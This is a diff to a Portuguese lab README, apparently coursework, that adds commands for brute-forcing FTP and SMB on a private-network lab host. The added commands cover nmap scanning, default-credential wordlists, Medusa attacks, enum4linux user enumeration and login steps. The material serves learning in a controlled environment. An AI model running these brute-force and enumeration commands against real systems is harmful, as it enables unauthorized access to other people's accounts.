@@ -30,6 +30,31 @@ Documentar os estudos e testes realizados em ambiente controlado sobre ataques d
 - **O que foi observado:** *(descreva o que você testou/aprendeu na aula)*
 - **Evidência:** `![Teste FTP](images/ftp.png)`
 
+
+Testar conectividade com o alvo (`ping.PNG`):
+```bash
+ping -c 3 192.168.56.101
+```
+
+Verificar portas abertas e versões dos serviços (`verificando portas abertas.PNG`):
+```bash
+nmap -sV -p 21,22,80,139,445 192.168.56.101
+```
+
+Criar wordlists para FTP (`Criando wordlists de usuários e senhas.PNG`):
+```bash
+echo -e "admin\nmsfadmin\nmaria\njoao\nroot" > usuários.txt
+echo -e "123456\npassword\nmsfadmin\nadmin" > senhas.txt
+```
+Ataque de força bruta no FTP com Medusa (`encontrando senhas.PNG`):
+```bash
+medusa -h 192.168.56.101 -U usuários.txt -P senhas.txt -M ftp -t 10
+```
+Conectar via FTP (`conexão ftp.PNG` / `Acesso ftp bem sucedido.PNG`):
+```bash
+ftp 192.168.56.101
+```
+
 ### 2. Formulário Web (DVWA)
 - **O que é:** *(explique brevemente o que é o DVWA e como funciona a autenticação em formulários web)*
 - **O que foi observado:** *(descreva o que você testou/aprendeu)*
@@ -39,6 +64,32 @@ Documentar os estudos e testes realizados em ambiente controlado sobre ataques d
 - **O que é:** *(explique brevemente o que é o SMB e o conceito de password spraying)*
 - **O que foi observado:** *(descreva o que você testou/aprendeu)*
 - **Evidência:** `![Teste SMB](images/smb.png)`
+
+Enumerar usuários e salvar saída (`enumeração de usuários.PNG`):
+```bash
+enum4linux -a 192.168.56.101 | tee enum_users.txt
+```
+
+Visualizar arquivo de enumeração (`Visualizando arquivo criado com a saída da enumeração.PNG`):
+```bash
+less enum_users.txt
+```
+
+Criar wordlists para SMB (`Criando wordlists smb.PNG`):
+```bash
+echo -e "user\nroot\nbackup\nmsfadmin\ngames\nsshd\nsyslog" > smb_usuários.txt
+echo -e "123456\npassword\nadmin\nWelcome123\nmsfadmin" > smb_senhas.txt
+```
+
+Ataque de força bruta no SMB com Medusa (`encontrando senhas smb.PNG`):
+```bash
+medusa -h 192.168.56.101 -U smb_usuários.txt -P smb_senhas.txt -M smbnt -t 2 -T 50
+```
+
+Listar compartilhamentos SMB com as credenciais encontradas (`Acesso smb bem sucedido.PNG`):
+```bash
+smbclient -L //192.168.56.101 -U msfadmin
+```
 
 ---
 
